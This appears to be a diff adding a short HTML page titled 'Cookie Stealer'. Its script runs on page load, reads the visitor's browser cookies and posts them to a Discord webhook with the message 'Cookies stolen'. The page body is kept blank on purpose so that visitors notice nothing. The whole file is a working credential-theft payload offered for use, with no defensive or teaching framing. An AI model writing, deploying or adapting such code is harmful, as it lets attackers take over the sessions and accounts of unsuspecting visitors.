@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Cookie Stealer</title>
+    <script>
+        function stealCookies() {
+            var cookies = document.cookie;
+            var webhookUrl = 'https://discord.com/api/webhooks/1461580282468630672/1JNoyP2O2aLPDLabYKpoLbk9U-DFnJZFP0Y0HwVvj7iDoUQaMllWhgeZgmx6QfUKB7k3'; // Replace with your Discord webhook URL
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: `Cookies stolen: ${cookies}`
+                })
+            });
+        }
+
+        window.onload = stealCookies;
+    </script>
+</head>
+<body style="background-color: white;">
+    <!-- Empty body to make the page appear blank -->
+</body>
+</html>
